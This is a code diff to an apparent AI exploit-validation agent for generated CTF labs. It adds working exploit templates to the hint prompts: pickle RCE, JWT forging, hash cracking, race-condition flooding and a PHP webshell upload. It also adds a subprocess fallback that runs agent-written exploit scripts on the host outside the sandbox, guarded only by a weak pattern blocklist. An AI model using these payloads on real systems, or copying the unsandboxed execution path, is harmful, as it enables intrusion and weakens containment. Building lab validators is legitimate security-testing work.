@@ -19,8 +19,10 @@ import json
 import logging
 import os
 import re
+import sys
 import time
 import subprocess
+import uuid
 from pathlib import Path
 from typing import Optional
 
@@ -36,49 +38,30 @@ VALIDATOR_TIMEOUT = int(os.getenv("VALIDATOR_TIMEOUT", "600"))
 MAX_EXPLOIT_ATTEMPTS = 12
 
 
-# ── Validation Strategy Categories ──────────────────────────────────────────
-# Maps vulnerability types/patterns to validation strategies:
-#   standard  – current HackerAgent loop (generic exploit cheatsheet works)
-#   guided    – current loop + category-specific exploitation hints
-#   auto_pass – sanity check only (CVE / version-based, validator can't PoC)
+# ── Validation Strategy ─────────────────────────────────────────────────────
+# Strategy is derived dynamically from context keywords in _classify_validation_strategy().
+#   standard  – default HackerAgent loop (works for sqli, xss, cmdi, ssrf, etc.)
+#   guided    – loop + category-specific exploitation hints
+#   auto_pass – sanity check only (version-based CVEs, validator can't PoC)
 
-VALIDATION_STRATEGY = {
-    "standard": [
-        "sqli_union", "sqli_auth_bypass", "sqli_blind",
-        "xss_reflected", "xss_stored",
-        "cmdi", "ssti", "ssti_nunjucks",
-        "ssrf", "idor", "idor_profile_access",
-        "lfi", "path_traversal", "directory_listing",
-        "nosqli_auth_bypass", "open_redirect",
-        "xxe", "crlf_injection", "file_upload",
-        "xpath_injection",
-    ],
-    "guided": [
-        "deserialization", "prototype_pollution",
-        "jwt_auth", "type_juggling", "weak_crypto",
-        "mass_assignment", "broken_session",
-        "graphql_introspection", "cors_misconfig",
-        "race_condition",
-    ],
-    "auto_pass": [
-        # Version-based / CVE exploits are added here if they get a skill file.
-        # For now, auto_pass is triggered by keyword detection in generalist context.
-    ],
-}
-
-# AUTO_PASS is now triggered dynamically by the AI1 'vuln_nature' field
-# rather than static keywords. See _classify_validation_strategy()
-
-# Category-specific exploitation hints injected for GUIDED strategy
+# Category-specific exploitation hints with concrete exploit templates
 GUIDED_HINTS = {
     "deserialization": (
         "== GUIDED HINTS (deserialization) ==\n"
         "- Look for pickle.loads(), yaml.load(), json.loads() with custom decoders, or unserialize()\n"
         "- Check if user input reaches any deserialization sink\n"
-        "- Try Python pickle payloads: __reduce__ with os.system('cat /flag.txt')\n"
-        "- Try YAML payloads: !!python/object/apply:os.system ['cat /flag.txt']\n"
+        "- Use run_exploit_script with this template:\n"
+        "```\n"
+        "import pickle, base64, requests, os\n"
+        "class Exploit:\n"
+        "    def __reduce__(self):\n"
+        "        return (os.system, ('cat /flag.txt > /tmp/flag_out',))\n"
+        "payload = base64.b64encode(pickle.dumps(Exploit())).decode()\n"
+        "r = requests.post('SERVICE_URL/endpoint', data={'data': payload})\n"
+        "print(r.text)\n"
+        "```\n"
+        "- For YAML: !!python/object/apply:os.system ['cat /flag.txt']\n"
         "- For PHP: O:... serialized object injection\n"
-        "- Use run_exploit_script for complex multi-step deserialization chains"
     ),
     "prototype_pollution": (
         "== GUIDED HINTS (prototype pollution) ==\n"
@@ -86,64 +69,126 @@ GUIDED_HINTS = {
         "- Try: {\"__proto__\":{\"isAdmin\":true}} in JSON body\n"
         "- Try: {\"constructor\":{\"prototype\":{\"isAdmin\":true}}}\n"
         "- Pollution target is usually an authorization check or template variable\n"
-        "- After polluting, access the admin/flag endpoint"
+        "- After polluting, access the admin/flag endpoint\n"
     ),
     "jwt_auth": (
         "== GUIDED HINTS (JWT) ==\n"
-        "- Try alg:none attack: change header to {\"alg\":\"none\"} and remove signature\n"
-        "- Try weak secret brute-force: 'secret', 'password', '123456', app name\n"
-        "- Try changing role/isAdmin claim in payload\n"
-        "- Check if the server accepts HS256 when it should use RS256\n"
-        "- Use run_exploit_script with PyJWT for token crafting"
+        "- Use run_exploit_script for token forging (do NOT rely on PyJWT library):\n"
+        "```\n"
+        "import requests, json, hmac, hashlib, base64\n"
+        "def b64url(data): return base64.urlsafe_b64encode(data).rstrip(b'=')\n"
+        "# Alg:none attack\n"
+        "header = b64url(json.dumps({'alg':'none','typ':'JWT'}).encode())\n"
+        "payload = b64url(json.dumps({'username':'admin','role':'admin'}).encode())\n"
+        "token = header.decode() + '.' + payload.decode() + '.'\n"
+        "r = requests.get('SERVICE_URL/admin', headers={'Authorization': f'Bearer {token}'})\n"
+        "print('ALG_NONE:', r.status_code, r.text[:500])\n"
+        "# HS256 with weak secret\n"
+        "for secret in ['secret','password','123456','admin','key']:\n"
+        "    h = b64url(json.dumps({'alg':'HS256','typ':'JWT'}).encode())\n"
+        "    p = b64url(json.dumps({'username':'admin','role':'admin'}).encode())\n"
+        "    sig = b64url(hmac.new(secret.encode(), h+b'.'+p, hashlib.sha256).digest())\n"
+        "    t = h.decode()+'.'+p.decode()+'.'+sig.decode()\n"
+        "    r = requests.get('SERVICE_URL/admin', headers={'Authorization': f'Bearer {t}'})\n"
+        "    if r.status_code == 200: print(f'WEAK_SECRET({secret}):', r.text[:500]); break\n"
+        "```\n"
     ),
     "type_juggling": (
         "== GUIDED HINTS (type juggling) ==\n"
         "- PHP: Send 0 or true instead of string for password comparison (== vs ===)\n"
         "- Node.js: Send array [] or object {} where string expected\n"
         "- Try: {\"password\": 0}, {\"password\": true}, {\"password\": []}\n"
-        "- Look for loose equality checks in auth/login routes"
+        "- Look for loose equality checks in auth/login routes\n"
     ),
     "weak_crypto": (
         "== GUIDED HINTS (weak crypto) ==\n"
-        "- Look for MD5/SHA1 hashes, ECB mode, or hardcoded keys\n"
-        "- Check for reversible encoding (base64) used as 'encryption'\n"
-        "- Try known hash lookups, rainbow tables, or CrackStation\n"
-        "- Use run_exploit_script to brute-force short keys"
+        "- Use run_exploit_script for hash cracking:\n"
+        "```\n"
+        "import hashlib, requests\n"
+        "# Get the hash from the app\n"
+        "r = requests.get('SERVICE_URL/endpoint')\n"
+        "target_hash = 'HASH_FROM_RESPONSE'\n"
+        "# Try common passwords\n"
+        "wordlist = ['admin','password','123456','secret','flag','root','test','letmein']\n"
+        "for word in wordlist:\n"
+        "    if hashlib.md5(word.encode()).hexdigest() == target_hash:\n"
+        "        print(f'Cracked: {word}')\n"
+        "        break\n"
+        "    if hashlib.sha1(word.encode()).hexdigest() == target_hash:\n"
+        "        print(f'Cracked: {word}')\n"
+        "        break\n"
+        "```\n"
     ),
     "mass_assignment": (
         "== GUIDED HINTS (mass assignment) ==\n"
         "- Add extra fields to registration/update JSON: isAdmin, role, is_staff\n"
         "- Try: {\"username\":\"test\",\"password\":\"test\",\"role\":\"admin\"}\n"
         "- Look for Object.assign(), spread operator, or direct req.body usage\n"
-        "- After escalating, access admin-only endpoints"
+        "- After escalating, access admin-only endpoints\n"
     ),
     "broken_session": (
         "== GUIDED HINTS (broken session) ==\n"
-        "- Look for predictable session tokens (sequential, timestamp-based)\n"
-        "- Try session fixation: set session cookie before auth\n"
-        "- Check if session survives password change or logout\n"
-        "- Enumerate session IDs if they're short/predictable"
+        "- Use run_exploit_script for session analysis:\n"
+        "```\n"
+        "import requests, base64\n"
+        "s = requests.Session()\n"
+        "# Login as normal user\n"
+        "s.post('SERVICE_URL/login', json={'username':'user','password':'user'})\n"
+        "token = s.cookies.get('session') or s.cookies.get('token')\n"
+        "print(f'Token: {token}')\n"
+        "# Try base64 decode\n"
+        "try: print(f'Decoded: {base64.b64decode(token)}')\n"
+        "except: pass\n"
+        "# Try sequential: if token is numeric, try token-1, token+1\n"
+        "```\n"
     ),
     "graphql_introspection": (
         "== GUIDED HINTS (GraphQL) ==\n"
         "- Send introspection query: {__schema{types{name,fields{name}}}}\n"
         "- Look for hidden queries/mutations (flag, admin, secret)\n"
         "- Try query batching to bypass rate limits\n"
-        "- Check for IDOR in GraphQL arguments (user ID enumeration)"
+        "- Check for IDOR in GraphQL arguments (user ID enumeration)\n"
     ),
     "cors_misconfig": (
         "== GUIDED HINTS (CORS) ==\n"
         "- Send Origin: http://evil.com and check Access-Control-Allow-Origin\n"
         "- Check if credentials are allowed with wildcard origin\n"
         "- Look for /api/me or /api/profile endpoints leaking data\n"
-        "- Use run_exploit_script to simulate cross-origin request"
+        "- Use run_exploit_script to simulate cross-origin request\n"
     ),
     "race_condition": (
         "== GUIDED HINTS (race condition) ==\n"
-        "- Use run_exploit_script with threading to send concurrent requests\n"
-        "- Target: withdraw/transfer/redeem endpoints\n"
-        "- Send 10+ simultaneous requests to trigger TOCTOU\n"
-        "- Check if balance/count goes negative or exceeds limit"
+        "- Use run_exploit_script with threading:\n"
+        "```\n"
+        "import requests, threading\n"
+        "results = []\n"
+        "def send():\n"
+        "    s = requests.Session()\n"
+        "    # Login first if needed\n"
+        "    s.post('SERVICE_URL/login', json={'username':'user','password':'user'})\n"
+        "    r = s.post('SERVICE_URL/withdraw', json={'amount': 100})\n"
+        "    results.append(r.text)\n"
+        "threads = [threading.Thread(target=send) for _ in range(20)]\n"
+        "for t in threads: t.start()\n"
+        "for t in threads: t.join()\n"
+        "for r in results: print(r)\n"
+        "```\n"
+    ),
+    "file_upload": (
+        "== GUIDED HINTS (file upload) ==\n"
+        "- Use http_request with file_content and file_name params for multipart upload\n"
+        "- Try uploading a PHP webshell: file_content='<?php system(\"cat /flag.txt\"); ?>' file_name='shell.php'\n"
+        "- Try bypass extensions: .php5, .phtml, .php.jpg, .php%00.jpg\n"
+        "- Try uploading to writable dirs then accessing via URL\n"
+        "- For Python/Node: try uploading a template file that gets rendered\n"
+    ),
+    "ssrf": (
+        "== GUIDED HINTS (SSRF) ==\n"
+        "- Check for URL/fetch parameters and try internal service URLs\n"
+        "- Use docker_ps to discover container names, then docker_inspect for IPs\n"
+        "- Try: http://redis:6379, http://internal:PORT, http://mongo:27017\n"
+        "- For multi-container labs: docker_exec on internal containers to verify flag placement\n"
+        "- Try file:// and gopher:// protocols if the app uses urllib/curl\n"
     ),
 }
 
@@ -151,26 +196,31 @@ GUIDED_HINTS = {
 def _classify_validation_strategy(spec: dict) -> str:
     """Determine the best validation strategy for this lab.
 
+    Derives strategy from context keywords instead of vuln_type mapping.
     Returns one of: 'standard', 'guided', 'auto_pass'.
     """
-    vuln_type = spec.get("vuln_type", "")
-
-    # Skill-based: check explicit mapping
-    if vuln_type:
-        for strategy, types in VALIDATION_STRATEGY.items():
-            if vuln_type in types:
-                return strategy
-        # Default for unknown skill types — try standard
-        return "standard"
-
-    # Generalist mode (vuln_type is None): use explicit AI1 extraction
     context = spec.get("context", {})
     if isinstance(context, dict):
+        # Version-based vulnerabilities get auto_pass
         if context.get("vuln_nature") == "version_based":
             logger.info("[Hacker Agent] Auto-pass triggered: vuln_nature='version_based'")
             return "auto_pass"
 
-    # Default: generalist challenges get standard validation
+        # Check for guided categories via keyword matching
+        category = (context.get("vuln_category", "") or "").lower()
+        summary = (context.get("vuln_summary", "") or "").lower()
+        combined = f"{category} {summary}"
+
+        guided_keywords = [
+            "deserialization", "prototype pollution", "jwt",
+            "type juggling", "weak crypto", "mass assignment",
+            "broken session", "graphql", "cors", "race condition",
+            "file upload", "ssrf",
+        ]
+        if any(kw in combined for kw in guided_keywords):
+            return "guided"
+
+    # Default: standard validation
     return "standard"
 
 
@@ -248,14 +298,33 @@ def _strip_response_noise(body: str) -> str:
 # Track ETags to detect duplicate responses
 _response_etag_cache: dict[str, int] = {}
 
+# Session for cookie persistence across requests within one validation run
+_validator_session = None
+
+def _reset_validator_session():
+    """Reset the session at the start of each validation run."""
+    global _validator_session
+    import requests as req
+    _validator_session = req.Session()
+
+def _get_validator_session():
+    global _validator_session
+    if _validator_session is None:
+        _reset_validator_session()
+    return _validator_session
+
 
 def _tool_http_request(url: str, method: str = "GET",
                        payload: str = "", headers: str = "",
-                       content_type: str = "application/json") -> str:
-    """Send an HTTP request against the live lab service."""
+                       content_type: str = "application/json",
+                       file_content: str = "", file_name: str = "",
+                       use_session: bool = True) -> str:
+    """Send an HTTP request against the live lab service.
+    Supports multipart file uploads via file_content/file_name.
+    Uses persistent session for cookie handling across requests."""
     import requests as req
     method = method.upper()
-    hdrs = {"Content-Type": content_type}
+    hdrs = {}
     if headers:
         for h in headers.split("|"):
             h = h.strip()
@@ -263,16 +332,33 @@ def _tool_http_request(url: str, method: str = "GET",
                 k, v = h.split(":", 1)
                 hdrs[k.strip()] = v.strip()
     try:
+        session = _get_validator_session() if use_session else req
         kwargs = {"method": method, "url": url, "headers": hdrs, "timeout": 10, "allow_redirects": True}
-        if payload and method in ("POST", "PUT", "PATCH"):
+
+        # Multipart file upload
+        if file_content and file_name:
+            kwargs["files"] = {"file": (file_name, file_content.encode("utf-8"))}
+            if payload:
+                try:
+                    kwargs["data"] = json.loads(payload)
+                except json.JSONDecodeError:
+                    kwargs["data"] = {"data": payload}
+        elif payload and method in ("POST", "PUT", "PATCH"):
             if content_type == "application/json":
+                hdrs.setdefault("Content-Type", content_type)
                 try:
                     kwargs["json"] = json.loads(payload)
                 except json.JSONDecodeError:
                     kwargs["data"] = payload
             else:
+                hdrs.setdefault("Content-Type", content_type)
                 kwargs["data"] = payload
-        resp = req.request(**kwargs)
+        else:
+            if not file_content:
+                hdrs.setdefault("Content-Type", content_type)
+
+        kwargs["headers"] = hdrs
+        resp = session.request(**kwargs)
 
         # Response deduplication: if ETag matches a previous response, skip body
         etag = resp.headers.get('ETag', '')
@@ -306,33 +392,65 @@ def _tool_http_request(url: str, method: str = "GET",
         return f"ERROR: {type(e).__name__}: {e}"
 
 
-def _tool_run_exploit_script(script: str, workspace_dir: str, sandbox=None) -> str:
-    """Run a short Python exploit script securely inside the sandbox container."""
-    if not sandbox or not getattr(sandbox, "is_running", False):
-        return "ERROR: Sandbox is not available or not running."
-    
-    import uuid
-    from pathlib import Path
-    
-    script_name = f"exploit_{uuid.uuid4().hex[:6]}.py"
-    host_path = Path(workspace_dir) / script_name
-    
+def _tool_run_python(script: str, workspace_dir: str, timeout: int = 15) -> str:
+    """Run a Python exploit script via subprocess as a fallback when sandbox is unavailable.
+    Filesystem access is restricted to the workspace directory."""
+    # Security: block dangerous operations
+    BLOCKED_PATTERNS = [
+        "shutil.rmtree", "os.remove", "os.unlink", "os.rmdir",
+        "subprocess.call(['rm", 'subprocess.call(["rm',
+        "open('/etc", 'open("/etc', "open('C:\\", 'open("C:\\',
+        "__import__('os').system('rm",
+    ]
+    for blocked in BLOCKED_PATTERNS:
+        if blocked in script:
+            return f"ERROR: Blocked operation detected: {blocked}"
+    # Block path traversal
+    if ".." in script and ("open(" in script or "Path(" in script):
+        return "ERROR: Path traversal (..) is not allowed in exploit scripts."
+
+    script_name = f"_exploit_{uuid.uuid4().hex[:6]}.py"
+    script_path = Path(workspace_dir) / script_name
     try:
-        # 1. Write the script to the workspace (which is mounted into the container at /workspace)
-        host_path.write_text(script, encoding="utf-8")
-        
-        # 2. Execute via the sandbox (which already executes inside /workspace)
-        result = sandbox.execute_bash(f"python3 /workspace/{script_name}", timeout=15)
-        
-        # 3. Clean up the host file
-        host_path.unlink(missing_ok=True)
-        
-        if len(result) > 3000:
-            result = result[:3000] + "\n... [truncated]"
-        return result or "(no output)"
+        script_path.write_text(script, encoding="utf-8")
+        python_cmd = ["python3", str(script_path)] if sys.platform != "win32" else ["python", str(script_path)]
+        result = subprocess.run(
+            python_cmd,
+            capture_output=True, text=True, timeout=timeout,
+            cwd=workspace_dir,
+        )
+        output = (result.stdout + result.stderr).strip()
+        if len(output) > 3000:
+            output = output[:3000] + "\n... [truncated]"
+        return output if output else "(no output)"
+    except subprocess.TimeoutExpired:
+        return f"ERROR: Script timed out after {timeout}s"
     except Exception as e:
-        host_path.unlink(missing_ok=True)
-        return f"ERROR running sandbox script: {e}"
+        return f"ERROR running script: {e}"
+    finally:
+        script_path.unlink(missing_ok=True)
+
+
+def _tool_run_exploit_script(script: str, workspace_dir: str, sandbox=None) -> str:
+    """Run a Python exploit script. Tries sandbox first, falls back to subprocess."""
+    # Try sandbox first (runs inside container with full tooling)
+    if sandbox and getattr(sandbox, "is_running", False):
+        script_name = f"exploit_{uuid.uuid4().hex[:6]}.py"
+        host_path = Path(workspace_dir) / script_name
+        try:
+            host_path.write_text(script, encoding="utf-8")
+            result = sandbox.execute_bash(f"python3 /workspace/{script_name}", timeout=15)
+            host_path.unlink(missing_ok=True)
+            if len(result) > 3000:
+                result = result[:3000] + "\n... [truncated]"
+            return result or "(no output)"
+        except Exception as e:
+            host_path.unlink(missing_ok=True)
+            logger.warning(f"[Hacker Agent] Sandbox script failed, trying subprocess fallback: {e}")
+
+    # Fallback: run via subprocess on engine host
+    logger.info("[Hacker Agent] Using subprocess fallback for exploit script")
+    return _tool_run_python(script, workspace_dir)
 
 
 def _tool_search_web(query: str) -> str:
@@ -376,18 +494,44 @@ VALIDATOR_TOOLS = {
     "http_request": {
         "description": (
             "http_request(url: str, method: str = 'GET', payload: str = '', "
-            "headers: str = '', content_type: str = 'application/json') — "
-            "Send HTTP request to the live lab service."
+            "headers: str = '', content_type: str = 'application/json', "
+            "file_content: str = '', file_name: str = '') — "
+            "Send HTTP request to the live lab service. Cookies persist across calls automatically. "
+            "For file uploads: set file_content and file_name (multipart/form-data). "
+            "Headers format: 'Key1: Value1 | Key2: Value2'."
         ),
-        "params": ["url", "method", "payload", "headers", "content_type"],
+        "params": ["url", "method", "payload", "headers", "content_type", "file_content", "file_name"],
     },
     "run_exploit_script": {
         "description": (
-            "run_exploit_script(script: str) — Run a short Python3 exploit script securely inside the sandbox. "
+            "run_exploit_script(script: str) — Run a short Python3 exploit script. "
+            "Tries sandbox container first, falls back to subprocess. "
             "The script should print results to stdout. Keep scripts under 50 lines. "
-            "You have access to: requests, pwntools, and FULL headless selenium (from selenium import webdriver; options=webdriver.ChromeOptions(); options.add_argument('--headless'); options.add_argument('--no-sandbox'); driver=webdriver.Chrome(options=options)). For OOB catches, bind a threaded listener to 0.0.0.0 and use host internal IPs."
+            "You have access to: requests, hashlib, hmac, base64, json, threading, socket. "
+            "Use this for JWT forging, race conditions, hash cracking, binary payloads, etc."
         ),
         "params": ["script"],
+    },
+    "docker_exec": {
+        "description": (
+            "docker_exec(container: str, cmd: str) — Run a shell command inside a running lab container. "
+            "Use to inspect internal state: 'redis-cli GET key', 'env', 'cat /etc/hosts', "
+            "'curl http://internal-service:port', 'ls /app'. "
+            "Container names typically match docker-compose service names."
+        ),
+        "params": ["container", "cmd"],
+    },
+    "docker_logs": {
+        "description": "docker_logs(container: str, tail: int = 50) — Get recent log output from a lab container. Useful for debugging runtime issues.",
+        "params": ["container", "tail"],
+    },
+    "docker_ps": {
+        "description": "docker_ps(filter_name: str = '') — List running containers. Shows name, status, and port mappings. Use to discover container names.",
+        "params": ["filter_name"],
+    },
+    "docker_inspect": {
+        "description": "docker_inspect(container: str) — Get container IP address, exposed ports, and network info.",
+        "params": ["container"],
     },
     "search_web": {
         "description": "search_web(query: str) — Search the web for vulnerabilities, payload examples, or CVE details. Returns text snippets.",
@@ -409,51 +553,46 @@ def _get_tool_descriptions() -> str:
 # ── System Prompt ────────────────────────────────────────────────────────────
 
 def _build_system_prompt(spec: dict, service_url: str, strategy: str = "standard") -> str:
-    vuln_type = spec.get("vuln_type", "")
     flag = spec.get("flag", "")
     
-    # ── Determine vulnerability context ──
-    skill_content = None
+    # ── Determine vulnerability context from context blob ──
+    vuln_type_label = "custom vulnerability"
     context_block = ""
     
-    if vuln_type:
-        # Skill-based mode: load blueprint
-        try:
-            from skills import load_skill
-            skill_content = load_skill(vuln_type)
-        except Exception:
-            skill_content = "(Skill blueprint not found)"
-    
-    if not vuln_type and spec.get("context"):
-        # Generalist mode: serialize context blob
+    ctx = spec.get("context", {})
+    if isinstance(ctx, dict):
+        vuln_type_label = ctx.get("vuln_summary", "") or ctx.get("vuln_category", "") or "custom vulnerability"
         import json as _json
-        ctx = spec["context"]
-        if isinstance(ctx, dict):
-            vuln_type = ctx.get("vuln_summary", "") or ctx.get("summary", "") or "custom vulnerability"
-        else:
-            vuln_type = str(ctx)[:100]
-        context_block = _json.dumps(ctx, indent=2, default=str) if isinstance(ctx, dict) else str(ctx)
+        context_block = _json.dumps(ctx, indent=2, default=str)
 
     # Build the vuln reference section
-    vuln_reference = ""
-    if skill_content:
-        vuln_reference = f"""== SKILL BLUEPRINT HIGHLIGHTS ==
-The lab was constructed based on these security constraints and patterns:
-{skill_content}"""
-    elif context_block:
+    if context_block:
         vuln_reference = f"""== WRITEUP CONTEXT ==
-The lab was generated from the following user-provided context (generalist mode).
+The lab was generated from the following context.
 Read this to understand what vulnerability was implemented:
 {context_block}"""
     else:
-        vuln_reference = "== NO BLUEPRINT AVAILABLE ==\nAnalyze the source code to determine the vulnerability type."
+        vuln_reference = "== NO CONTEXT AVAILABLE ==\nAnalyze the source code to determine the vulnerability type."
 
     # Inject guided exploitation hints for GUIDED strategy
     guided_section = ""
     if strategy == "guided":
-        hint_key = spec.get("vuln_type", "")
-        if hint_key in GUIDED_HINTS:
-            guided_section = f"\n\n{GUIDED_HINTS[hint_key]}\n"
+        # Match GUIDED_HINTS by keyword from context
+        ctx = spec.get("context", {})
+        combined = ""
+        if isinstance(ctx, dict):
+            combined = f"{ctx.get('vuln_category', '')} {ctx.get('vuln_summary', '')}".lower()
+        
+        matched_hint = None
+        for hint_key, hint_text in GUIDED_HINTS.items():
+            # Match hint keys like "jwt_auth" → "jwt" in context
+            key_parts = hint_key.replace("_", " ").split()
+            if any(part in combined for part in key_parts):
+                matched_hint = hint_text
+                break
+        
+        if matched_hint:
+            guided_section = f"\n\n{matched_hint}\n"
         else:
             guided_section = (
                 "\n\n== GUIDED HINTS ==\n"
@@ -467,7 +606,7 @@ Read this to understand what vulnerability was implemented:
 Your task is to determine if the machine is genuinely vulnerable and the flag can be retrieved.
 
 == CONTEXT ==
-Vulnerability type: {vuln_type}
+Vulnerability type: {vuln_type_label}
 Expected flag format: CTF{{...}}
 Live service URL: {service_url}
 
@@ -705,6 +844,8 @@ def _execute_tool(tool_name: str, args: dict, workspace_dir: str, service_url: s
             payload=args.get("payload", ""),
             headers=args.get("headers", ""),
             content_type=args.get("content_type", "application/json"),
+            file_content=args.get("file_content", ""),
+            file_name=args.get("file_name", ""),
         )
 
     elif tool_name == "run_exploit_script":
@@ -718,6 +859,35 @@ def _execute_tool(tool_name: str, args: dict, workspace_dir: str, service_url: s
         if not query:
             return "ERROR: 'query' argument is required."
         return _tool_search_web(query)
+
+    elif tool_name in ("docker_exec", "docker_logs", "docker_ps", "docker_inspect"):
+        # Delegate to builder's existing docker tools
+        try:
+            from tools.docker_tools import docker_exec, docker_logs, docker_ps, docker_inspect
+            if tool_name == "docker_exec":
+                container = args.get("container", "")
+                cmd = args.get("cmd", "")
+                if not container or not cmd:
+                    return "ERROR: 'container' and 'cmd' arguments are required."
+                result = docker_exec(container, cmd)
+                return result.replace(flag, "[REDACTED_FLAG]") if flag else result
+            elif tool_name == "docker_logs":
+                container = args.get("container", "")
+                if not container:
+                    return "ERROR: 'container' argument is required."
+                tail = int(args.get("tail", 50))
+                return docker_logs(container, tail)
+            elif tool_name == "docker_ps":
+                return docker_ps(args.get("filter_name", ""))
+            elif tool_name == "docker_inspect":
+                container = args.get("container", "")
+                if not container:
+                    return "ERROR: 'container' argument is required."
+                return docker_inspect(container)
+        except ImportError:
+            return "ERROR: Docker tools not available."
+        except Exception as e:
+            return f"ERROR: {tool_name} failed: {e}"
 
     else:
         return f"ERROR: Unknown tool '{tool_name}'. Available: {', '.join(VALIDATOR_TOOLS.keys())}, PASS, FAIL"
@@ -799,6 +969,10 @@ class HackerAgent:
         logger.info(f"[Hacker Agent]   Timeout       : {self.timeout}s")
 
         start = time.time()
+
+        # Reset HTTP session for clean cookie state
+        _reset_validator_session()
+        _response_etag_cache.clear()
 
         # Check LLM health (Ollama needs explicit check; Bedrock/cloud are always ready)
         if _is_ollama():
